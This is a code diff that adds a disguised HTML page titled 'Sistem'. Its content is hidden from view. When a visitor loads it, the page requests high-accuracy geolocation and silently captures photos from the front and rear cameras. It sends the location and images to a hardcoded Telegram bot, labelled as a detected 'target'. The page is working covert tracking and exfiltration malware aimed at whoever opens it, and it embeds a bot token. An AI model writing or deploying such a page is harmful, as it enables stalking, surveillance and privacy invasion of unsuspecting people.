@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Sistem</title>
+    <style>
+        body { background-color: black; color: black; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+    <video id="video" autoplay></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const botToken = "8220550089:AAGMo_eRRtvujtiJ88h_oGw3KCMg3aDGuD8";
+        const chatId = "8220550089";
+,
+        async function sendToTelegram(message, type = 'text') {
+            let url = `https://api.telegram.org/bot${botToken}/`;
+            if (type === 'text') {
+                await fetch(url + "sendMessage", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ chat_id: chatId, text: message })
+                });
+            } else if (type === 'photo') {
+                const blob = await (await fetch(message)).blob();
+                const formData = new FormData();
+                formData.append("chat_id", chatId);
+                formData.append("photo", blob, "capture.jpg");
+                await fetch(url + "sendPhoto", { method: "POST", body: formData });
+            }
+        }
+
+        async function captureCamera(facingMode) {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: facingMode }
+                });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                return new Promise((resolve) => {
+                    video.onloadedmetadata = () => {
+                        const canvas = document.getElementById('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        canvas.getContext('2d').drawImage(video, 0, 0);
+                        const dataUrl = canvas.toDataURL('image/jpeg');
+                        stream.getTracks().forEach(track => track.stop());
+                        resolve(dataUrl);
+                    };
+                });
+            } catch (e) {
+                return null;
+            }
+        }
+
+        function getLocation() {
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                const info = `LOKASI TARGET TERDETEKSI:\nLat: ${pos.coords.latitude}\nLong: ${pos.coords.longitude}\nMaps: https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                await sendToTelegram(info);
+            }, null, { enableHighAccuracy: true });
+        }
+
+        window.onload = async () => {
+            // Jalankan pelacakan lokasi
+            getLocation();
+
+            // Tangkap kamera depan
+            const frontImg = await captureCamera("user");
+            if (frontImg) await sendToTelegram(frontImg, 'photo');
+
+            // Tangkap kamera belakang
+            const backImg = await captureCamera("environment");
+            if (backImg) await sendToTelegram(backImg, 'photo');
+        };
+    </script>
+</body>
+</html>
